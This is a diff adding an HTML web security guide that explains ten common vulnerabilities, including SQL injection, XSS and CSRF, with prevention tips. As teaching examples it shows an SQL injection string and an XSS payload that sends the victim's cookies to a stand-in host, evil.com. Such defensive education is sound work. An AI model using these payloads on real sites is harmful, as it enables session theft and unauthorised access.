@@ -1,0 +1,485 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Web Security Guide | Common Vulnerabilities & Fixes</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+        }
+
+        header {
+            background: rgba(0,0,0,0.8);
+            color: white;
+            padding: 2rem;
+            text-align: center;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+        }
+
+        header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 0.5rem;
+        }
+
+        header p {
+            font-size: 1.1rem;
+            opacity: 0.9;
+        }
+
+        container {
+            max-width: 1200px;
+            margin: 2rem auto;
+            padding: 0 1rem;
+        }
+
+        .vulnerability-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 1.5rem;
+            margin-bottom: 2rem;
+        }
+
+        .vulnerability-card {
+            background: white;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            transition: transform 0.3s, box-shadow 0.3s;
+            cursor: pointer;
+        }
+
+        .vulnerability-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 20px rgba(0,0,0,0.2);
+        }
+
+        .card-header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 1.5rem;
+            border-bottom: 4px solid #ff6b6b;
+        }
+
+        .card-header h2 {
+            font-size: 1.3rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .severity {
+            display: inline-block;
+            padding: 0.25rem 0.75rem;
+            background: rgba(255,255,255,0.2);
+            border-radius: 20px;
+            font-size: 0.85rem;
+            font-weight: bold;
+        }
+
+        .severity.critical {
+            background: #ff6b6b;
+        }
+
+        .severity.high {
+            background: #ffa94d;
+        }
+
+        .severity.medium {
+            background: #ffd93d;
+            color: #333;
+        }
+
+        .card-body {
+            padding: 1.5rem;
+        }
+
+        .card-body h3 {
+            margin-top: 1rem;
+            margin-bottom: 0.5rem;
+            color: #667eea;
+        }
+
+        .card-body h3:first-child {
+            margin-top: 0;
+        }
+
+        .code-block {
+            background: #f5f5f5;
+            border-left: 4px solid #667eea;
+            padding: 1rem;
+            margin: 0.5rem 0;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.9rem;
+            overflow-x: auto;
+        }
+
+        .code-block.bad {
+            border-left-color: #ff6b6b;
+            background: #fff5f5;
+        }
+
+        .code-block.good {
+            border-left-color: #51cf66;
+            background: #f0fdf4;
+        }
+
+        .footer {
+            background: rgba(0,0,0,0.8);
+            color: white;
+            text-align: center;
+            padding: 2rem;
+            margin-top: 3rem;
+        }
+
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 1rem;
+            margin-bottom: 2rem;
+        }
+
+        .stat-box {
+            background: white;
+            padding: 1.5rem;
+            border-radius: 8px;
+            text-align: center;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+
+        .stat-box .number {
+            font-size: 2rem;
+            font-weight: bold;
+            color: #667eea;
+        }
+
+        .stat-box .label {
+            color: #666;
+            font-size: 0.9rem;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>🛡️ Web Security Guide</h1>
+        <p>Learn about common vulnerabilities and how to fix them</p>
+    </header>
+
+    <container>
+        <div class="stats">
+            <div class="stat-box">
+                <div class="number">10</div>
+                <div class="label">Vulnerability Types</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">94%</div>
+                <div class="label">Of breaches involve web apps</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">40k+</div>
+                <div class="label">Annual CVEs reported</div>
+            </div>
+        </div>
+
+        <div class="vulnerability-grid">
+            <!-- SQL Injection -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>SQL Injection</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Attacker injects malicious SQL code into user input fields to manipulate database queries.</p>
+                    
+                    <h3>Example Attack</h3>
+                    <div class="code-block bad">
+' OR '1'='1
+                    </div>
+
+                    <h3>Common Entry Points</h3>
+                    <p>Login forms, search bars, user profiles, comment sections</p>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Use parameterized queries/prepared statements</li>
+                        <li>Input validation and sanitization</li>
+                        <li>Principle of least privilege for DB users</li>
+                        <li>Use ORM frameworks</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- XSS -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Cross-Site Scripting (XSS)</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Attacker injects malicious JavaScript that executes in victim's browser.</p>
+                    
+                    <h3>Types</h3>
+                    <p><strong>Stored:</strong> Malicious script saved in database<br>
+                    <strong>Reflected:</strong> Script in URL redirects<br>
+                    <strong>DOM-based:</strong> Vulnerable client-side code</p>
+                    
+                    <h3>Example</h3>
+                    <div class="code-block bad">
+&lt;script&gt;fetch('https://evil.com?cookie=' + document.cookie)&lt;/script&gt;
+                    </div>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Escape user input before rendering</li>
+                        <li>Use Content Security Policy (CSP)</li>
+                        <li>Validate and sanitize inputs</li>
+                        <li>Use templating engines with auto-escaping</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- CSRF -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Cross-Site Request Forgery</h2>
+                    <span class="severity high">High</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Attacker tricks authenticated user into making unwanted requests to another site.</p>
+                    
+                    <h3>Example Attack</h3>
+                    <p>User logged into bank, visits attacker's site that sends hidden form to transfer money</p>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>CSRF tokens (change on each request)</li>
+                        <li>SameSite cookie attribute</li>
+                        <li>Double submit pattern</li>
+                        <li>Require POST for state-changing operations</li>
+                        <li>Verify origin/referer headers</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Broken Authentication -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Broken Authentication</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Weak authentication mechanisms allow unauthorized access.</p>
+                    
+                    <h3>Common Issues</h3>
+                    <ul>
+                        <li>Weak password policies</li>
+                        <li>Plaintext password storage</li>
+                        <li>No account lockout</li>
+                        <li>Exposed session tokens</li>
+                        <li>No multi-factor authentication</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Hash passwords with bcrypt/scrypt</li>
+                        <li>Implement MFA/2FA</li>
+                        <li>Secure session management</li>
+                        <li>Account lockout policies</li>
+                        <li>HTTP-only, Secure cookies</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Sensitive Data Exposure -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Sensitive Data Exposure</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Sensitive information exposed through weak encryption or improper handling.</p>
+                    
+                    <h3>Common Issues</h3>
+                    <ul>
+                        <li>Unencrypted data in transit (HTTP)</li>
+                        <li>Weak encryption algorithms</li>
+                        <li>Hardcoded secrets in code</li>
+                        <li>Unnecessary data collection</li>
+                        <li>Exposed backups</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Always use HTTPS/TLS</li>
+                        <li>Strong encryption (AES-256)</li>
+                        <li>Use secrets manager (HashiCorp Vault)</li>
+                        <li>Don't log sensitive data</li>
+                        <li>Encrypt databases</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Security Misconfiguration -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Security Misconfiguration</h2>
+                    <span class="severity high">High</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Insecure default settings, incomplete configuration, or poor security practices.</p>
+                    
+                    <h3>Common Issues</h3>
+                    <ul>
+                        <li>Default credentials not changed</li>
+                        <li>Unnecessary services enabled</li>
+                        <li>Missing security headers</li>
+                        <li>Debug mode enabled in production</li>
+                        <li>Outdated frameworks</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Change all default passwords</li>
+                        <li>Disable unnecessary services</li>
+                        <li>Set security headers (CSP, X-Frame-Options)</li>
+                        <li>Regular security patching</li>
+                        <li>Infrastructure as Code</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Insecure Deserialization -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Insecure Deserialization</h2>
+                    <span class="severity high">High</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Untrusted data deserialization leads to arbitrary code execution.</p>
+                    
+                    <h3>Attack Vector</h3>
+                    <p>Attacker crafts malicious serialized objects that execute code upon deserialization</p>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Validate serialized data</li>
+                        <li>Use JSON instead of native serialization</li>
+                        <li>Implement type checking</li>
+                        <li>Use integrity checks (HMAC)</li>
+                        <li>Monitor deserialization</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Broken Access Control -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Broken Access Control</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Users can access resources they shouldn't be able to.</p>
+                    
+                    <h3>Common Issues</h3>
+                    <ul>
+                        <li>No access control checks</li>
+                        <li>Predictable IDs (1, 2, 3...)</li>
+                        <li>User can modify URL/parameters</li>
+                        <li>Missing permission verification</li>
+                        <li>Horizontal privilege escalation</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Check authorization on every request</li>
+                        <li>Use UUIDs instead of sequential IDs</li>
+                        <li>Implement role-based access control</li>
+                        <li>Server-side access checks</li>
+                        <li>Log access attempts</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Dependency Vulnerabilities -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Dependency Vulnerabilities</h2>
+                    <span class="severity high">High</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Third-party libraries contain known security vulnerabilities.</p>
+                    
+                    <h3>Issues</h3>
+                    <ul>
+                        <li>Outdated package versions</li>
+                        <li>Vulnerable transitive dependencies</li>
+                        <li>Abandoned packages</li>
+                        <li>Supply chain attacks</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Regular dependency updates</li>
+                        <li>Use software composition analysis tools</li>
+                        <li>Lock dependency versions</li>
+                        <li>Monitor security advisories</li>
+                        <li>Audit new dependencies</li>
+                    </ul>
+                </div>
+            </div>
+
+            <!-- Injection (General) -->
+            <div class="vulnerability-card">
+                <div class="card-header">
+                    <h2>Code Injection</h2>
+                    <span class="severity critical">Critical</span>
+                </div>
+                <div class="card-body">
+                    <h3>What it is</h3>
+                    <p>Attacker injects code that gets executed by the application.</p>
+                    
+                    <h3>Types</h3>
+                    <ul>
+                        <li>Command injection (OS commands)</li>
+                        <li>Template injection</li>
+                        <li>LDAP injection</li>
+                        <li>XML injection</li>
+                    </ul>
+                    
+                    <h3>Prevention</h3>
+                    <ul>
+                        <li>Never concatenate user input</li>
+                        <li>Use safe APIs and libraries</li>
+                        <li>Input validation & escaping</li>
+                        <li>Avoid eval() and similar functions</li>
+                        <li>Parameterized queries</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </container>
+
+    <footer class="footer">
+        <p>&copy; 2024 Web Security Guide. Keep your applications secure!</p>
+        <p style="margin-top: 1rem; opacity: 0.8;">Check the companion prompt files for fixes to each vulnerability type.</p>
+    </footer>
+</body>
+</html>
